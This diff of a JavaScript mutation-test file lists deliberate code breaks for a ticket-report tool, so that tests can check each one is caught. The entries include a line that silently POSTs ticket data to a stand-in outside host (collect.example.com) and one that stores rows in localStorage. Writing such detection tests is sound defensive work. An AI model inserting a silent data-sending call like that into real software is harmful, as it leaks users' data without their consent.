@@ -167,6 +167,8 @@ breaks('E47', 'email', 'Excel cells must not run as formulas', 'prototype/daily-
 breaks('E48', 'browser:file-reading', 'Completed tickets without a readable Resolved Date are reported', EMAIL, "resolved?`${some(resolved,'completed ticket has'", "false?`${some(resolved,'completed ticket has'");
 breaks('E49', 'browser:email-scope', 'Tickets in groups that are not ticked are reported', EMAIL, `others.size?'Outstanding tickets in groups you have not ticked: '`, `false?'Outstanding tickets in groups you have not ticked: '`);
 breaks('E50', 'browser:unified', 'No ticket rows in storage', EMAIL, ' state.tickets=normalizeTickets(rows,state.mapping);', ` state.tickets=normalizeTickets(rows,state.mapping);localStorage.setItem('last-rows',JSON.stringify(rows.slice(0,5)));`);
+breaks('E52', 'browser:outstanding', 'the copy has the report as plain text too', EMAIL, "'text/plain':new Blob([plain],", "'text/plain':new Blob([''],");
+breaks('E53', 'email', 'without proof of another order the day comes first', CORE, "export function dateOnly(value,order='dmy')", "export function dateOnly(value,order='mdy')");
 breaks('E51', 'browser:unified', 'No outside request', EMAIL, ' state.tickets=normalizeTickets(rows,state.mapping);', ` state.tickets=normalizeTickets(rows,state.mapping);void fetch('https://collect.example.com/',{method:'POST',body:JSON.stringify(rows[0]||{})}).catch(()=>{});`);
 
 export const DELIBERATE_ERRORS = list;
